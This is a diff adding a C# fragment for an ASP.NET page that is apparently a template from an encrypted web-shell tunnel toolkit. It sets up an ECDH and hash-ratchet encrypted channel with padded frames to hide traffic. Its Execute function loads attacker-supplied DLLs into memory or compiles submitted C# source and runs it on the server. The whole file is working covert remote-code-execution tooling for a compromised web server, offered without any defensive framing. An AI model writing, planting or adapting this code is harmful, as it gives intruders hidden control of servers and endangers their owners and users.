@@ -1,0 +1,183 @@
+// One-time-DH + hash ratchet channel. Only DH public values go on the wire.
+// The chain lives in a static Dictionary (per compiled page class); no files.
+
+private const string KEY_B64 = "{{MAGIC_KEY_B64}}";
+private const int MaxUses = 16;
+private const long TTL = 120;
+
+private sealed class St {
+    public byte[] Cur, Prev;
+    public int Uses;
+    public long Ts;
+    public bool PrevUsed;
+    public St(byte[] cur, byte[] prev, int uses, long ts, bool prevUsed) {
+        Cur = cur; Prev = prev; Uses = uses; Ts = ts; PrevUsed = prevUsed;
+    }
+}
+private static readonly Dictionary<string, St> Map = new Dictionary<string, St>();
+private static readonly object Sync = new object();
+
+private static byte[] B64D(string s) {
+    if (s == null) return new byte[0];
+    var b = new StringBuilder(s.Length);
+    for (int i = 0; i < s.Length; i++) {
+        char c = s[i];
+        if (c == ' ' || c == '\t' || c == '\r' || c == '\n') continue;
+        if (!((c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z') || (c >= '0' && c <= '9') || c == '+' || c == '/' || c == '='))
+            throw new FormatException("invalid base64 char at " + i);
+        b.Append(c);
+    }
+    return Convert.FromBase64String(b.ToString());
+}
+private static byte[] HexB(string s) { byte[] b = new byte[s.Length / 2]; for (int i = 0; i < b.Length; i++) b[i] = Convert.ToByte(s.Substring(i * 2, 2), 16); return b; }
+private static string B64E(byte[] b) { return Convert.ToBase64String(b); }
+private static byte[] Concat(params byte[][] a) {
+    int t = 0; foreach (byte[] x in a) t += x.Length;
+    byte[] r = new byte[t]; int o = 0;
+    foreach (byte[] x in a) { System.Buffer.BlockCopy(x, 0, r, o, x.Length); o += x.Length; }
+    return r;
+}
+private static byte[] Slice(byte[] b, int off, int len) {
+    byte[] r = new byte[len]; System.Buffer.BlockCopy(b, off, r, 0, len); return r;
+}
+private static byte[] RandomBytes(int n) { byte[] b = new byte[n]; using (RandomNumberGenerator r = RandomNumberGenerator.Create()) r.GetBytes(b); return b; }
+private static byte[] Sha256(byte[] d) { using (SHA256 sha = SHA256.Create()) return sha.ComputeHash(d); }
+private static byte[] HmacFull(byte[] k, byte[] d) { using (HMACSHA256 h = new HMACSHA256(k)) return h.ComputeHash(d); }
+private static byte[] Tag(byte[] k, string label, byte[] a, byte[] b) { return Slice(HmacFull(k, Concat(Str(label), a, b)), 0, 4); }
+private static byte[] AesCtr(byte[] k, byte[] iv, byte[] data) {
+    // Manual CTR over AES-ECB: .NET Framework does not expose CipherMode.CTR.
+    using (Aes a = Aes.Create()) {
+        a.Key = k; a.Mode = CipherMode.ECB; a.Padding = PaddingMode.None;
+        using (ICryptoTransform t = a.CreateEncryptor()) {
+            byte[] ctr = (byte[])iv.Clone();
+            byte[] outb = new byte[data.Length];
+            byte[] ks = new byte[16];
+            for (int off = 0; off < data.Length; off += 16) {
+                t.TransformBlock(ctr, 0, 16, ks, 0);
+                int n = Math.Min(16, data.Length - off);
+                for (int i = 0; i < n; i++) outb[off + i] = (byte)(data[off + i] ^ ks[i]);
+                for (int i = 15; i >= 0; i--) { ctr[i]++; if (ctr[i] != 0) break; }
+            }
+            return outb;
+        }
+    }
+}
+private static bool Eq(byte[] a, byte[] b) {
+    if (a == null || b == null || a.Length != b.Length) return false;
+    int x = 0; for (int i = 0; i < a.Length; i++) x |= a[i] ^ b[i];
+    return x == 0;
+}
+private static byte[] Str(string s) { return Encoding.UTF8.GetBytes(s); }
+private static byte[] EncKey(byte[] k) { return Sha256(Concat(k, Str("aspa-e"))); }
+private static byte[] MacKey(byte[] k) { return Sha256(Concat(k, Str("aspa-m"))); }
+private static byte[] Step(byte[] k) { return HmacFull(k, Str("aspa-step")); }
+private static byte[] Root(byte[] z, byte[] key, byte[] c, byte[] s, byte[] r, byte[] r2) {
+    return Sha256(Concat(z, key, c, s, r, r2, Str("aspa-root")));
+}
+private static byte[] Mix(byte[] kp, byte[] root) {
+    return HmacFull(Concat(HmacFull(kp, Str("aspa-mix")), HmacFull(root, Str("aspa-mix"))), Str("aspa-step2"));
+}
+
+private static byte[] Pub(ECDiffieHellmanCng e) { byte[] b = e.Key.Export(CngKeyBlobFormat.EccPublicBlob), raw = new byte[65]; raw[0] = 4; System.Buffer.BlockCopy(b, 8, raw, 1, 64); return raw; }
+private static CngKey Import(byte[] raw) { if (raw.Length != 65 || raw[0] != 4) throw new CryptographicException(); byte[] b = new byte[8 + 64]; b[0] = 0x45; b[1] = 0x43; b[2] = 0x4B; b[3] = 0x31; b[4] = 32; System.Buffer.BlockCopy(raw, 1, b, 8, 64); return CngKey.Import(b, CngKeyBlobFormat.EccPublicBlob); }
+private static bool PadOk(int n) {
+    // v3: LEN=4B (R16|LEN4|CT|TAG4).
+    if (n < 24) return false;
+    int[] b = { 64, 128, 256, 512, 1024, 2048, 4096 };
+    for (int i = 0; i < b.Length; i++) if (n == b[i]) return true;
+    return n > 4096 && n % 4096 == 0;
+}
+private static int PadLen(int total) {
+    int[] b = { 64, 128, 256, 512, 1024, 2048, 4096 };
+    for (int i = 0; i < b.Length; i++) if (total <= b[i]) return b[i];
+    return ((total + 4095) / 4096) * 4096;
+}
+private static byte[] Build(byte[] k, string label, byte[] data) {
+    if (data.Length > int.MaxValue - 64) return null;
+    byte[] r = RandomBytes(16);
+    int baseLen = 16 + 4 + data.Length + 4;
+    int total = PadLen(baseLen);
+    int pad = total - baseLen;
+    byte[] block = new byte[total - 20];
+    block[0] = (byte)(data.Length >> 24); block[1] = (byte)(data.Length >> 16); block[2] = (byte)(data.Length >> 8); block[3] = (byte)data.Length;
+    System.Buffer.BlockCopy(data, 0, block, 4, data.Length);
+    if (pad > 0) { byte[] p = RandomBytes(pad); System.Buffer.BlockCopy(p, 0, block, 4 + data.Length, pad); }
+    byte[] ct = AesCtr(EncKey(k), r, block);
+    return Concat(r, ct, Tag(MacKey(k), label, r, ct));
+}
+private static byte[] Open(byte[] f, byte[] k, string label) {
+    if (f.Length < 24) return null;
+    byte[] r = Slice(f, 0, 16);
+    byte[] ct = Slice(f, 16, f.Length - 20);
+    byte[] tag = Slice(f, f.Length - 4, 4);
+    if (!Eq(tag, Tag(MacKey(k), label, r, ct))) return null;
+    byte[] block = AesCtr(EncKey(k), r, ct);
+    long n = ((long)(block[0] & 0xff) << 24) | ((long)(block[1] & 0xff) << 16) | ((long)(block[2] & 0xff) << 8) | (long)(block[3] & 0xff);
+    if (n > block.Length - 4) return null;
+    return Slice(block, 4, (int)n);
+}
+private static bool TagOk(byte[] f, byte[] k, string label) {
+    if (!PadOk(f.Length)) return false;
+    byte[] r = Slice(f, 0, 16);
+    byte[] ct = Slice(f, 16, f.Length - 20);
+    byte[] tag = Slice(f, f.Length - 4, 4);
+    return Eq(tag, Tag(MacKey(k), label, r, ct));
+}
+private static void Wipe(St s) {
+    if (s == null) return;
+    if (s.Cur != null) Array.Clear(s.Cur, 0, s.Cur.Length);
+    if (s.Prev != null) Array.Clear(s.Prev, 0, s.Prev.Length);
+}
+private static long Now() { return (long)(DateTime.UtcNow - new DateTime(1970, 1, 1, 0, 0, 0, DateTimeKind.Utc)).TotalSeconds; }
+private static byte[] ReadAll(Stream s) {
+    using (MemoryStream ms = new MemoryStream()) { s.CopyTo(ms); return ms.ToArray(); }
+}
+
+
+private static readonly object AeLock = new object();
+private static readonly System.Collections.Generic.Dictionary<string, System.Reflection.Assembly> AeCache = new System.Collections.Generic.Dictionary<string, System.Reflection.Assembly>();
+// Reuse the C# source compiler used by the other tunnel templates.
+private static string Execute(byte[] encodedSource) {
+    byte[] pkg = B64D(Encoding.UTF8.GetString(encodedSource));
+if (pkg != null && pkg.Length > 65 && pkg[0] == (byte)'C') {
+    string h = Encoding.ASCII.GetString(pkg, 1, 64);
+    string pstr = Encoding.UTF8.GetString(pkg, 65, pkg.Length - 65);
+    string akey = Convert.ToBase64String(HexB(h));
+    System.Reflection.Assembly asm; lock (AeLock) { if (!AeCache.TryGetValue(akey, out asm)) { return "ASPARTAME_NEED_DLL"; } }
+    System.Type ae = asm.GetType("Ae");
+    object inst = System.Activator.CreateInstance(ae, new object[]{ pstr, Path.GetDirectoryName(System.Web.HttpContext.Current.Request.PhysicalPath), asm });
+    return Convert.ToString(ae.GetMethod("Run").Invoke(inst, null));
+}
+if (pkg != null && pkg.Length > 8 && pkg[0]==(byte)'A' && pkg[1]==(byte)'S' && pkg[2]==(byte)'E' && pkg[3]==(byte)'X') {
+    int dl = ((pkg[4]&255)<<24)|((pkg[5]&255)<<16)|((pkg[6]&255)<<8)|(pkg[7]&255);
+    byte[] dll = new byte[dl]; System.Buffer.BlockCopy(pkg, 8, dll, 0, dl);
+    string pstr = Encoding.UTF8.GetString(pkg, 8 + dl, pkg.Length - 8 - dl);
+    string akey; using (var sha = System.Security.Cryptography.SHA256.Create()) akey = Convert.ToBase64String(sha.ComputeHash(dll));
+    System.Reflection.Assembly asm; lock (AeLock) { if (!AeCache.TryGetValue(akey, out asm)) { asm = System.Reflection.Assembly.Load(dll); if (AeCache.Count >= 4) AeCache.Clear(); AeCache[akey] = asm; } }
+    System.Type ae = asm.GetType("Ae");
+    object inst = System.Activator.CreateInstance(ae, new object[]{ pstr, Path.GetDirectoryName(System.Web.HttpContext.Current.Request.PhysicalPath), asm });
+    return Convert.ToString(ae.GetMethod("Run").Invoke(inst, null));
+}
+string s = Encoding.UTF8.GetString(B64D(Encoding.UTF8.GetString(encodedSource)));
+    s = s.Replace("public static void run(HttpResponse r)", "public static string run()");
+    s = s.Replace("r.Write(", "__o.Write(").Replace("r.Flush()", "__o.Flush()").Replace("return;", "return __o.ToString();");
+    s = s.Replace("public static string run() {", "public static string run() { StringWriter __o = new StringWriter();");
+    int end = s.LastIndexOf("\n  }\n}");
+    if (end < 0) throw new Exception("bad source");
+    s = s.Substring(0, end) + "\n  return __o.ToString();" + s.Substring(end);
+    CSharpCodeProvider cp = new CSharpCodeProvider();
+    CompilerParameters par = new CompilerParameters();
+    par.GenerateInMemory = true;
+    par.ReferencedAssemblies.Add("System.dll");
+    par.ReferencedAssemblies.Add("System.Data.dll");
+    par.ReferencedAssemblies.Add("System.Core.dll");
+    par.ReferencedAssemblies.Add("System.Web.dll");
+    par.ReferencedAssemblies.Add("Microsoft.CSharp.dll");
+    CompilerResults r = cp.CompileAssemblyFromSource(par, s);
+    if (r.Errors.HasErrors) {
+        string errs = "";
+        foreach (CompilerError ce in r.Errors) errs += ce.ToString() + ";";
+        throw new Exception(errs);
+    }
+    return Convert.ToString(r.CompiledAssembly.GetType("R").GetMethod("run").Invoke(null, null));
+}
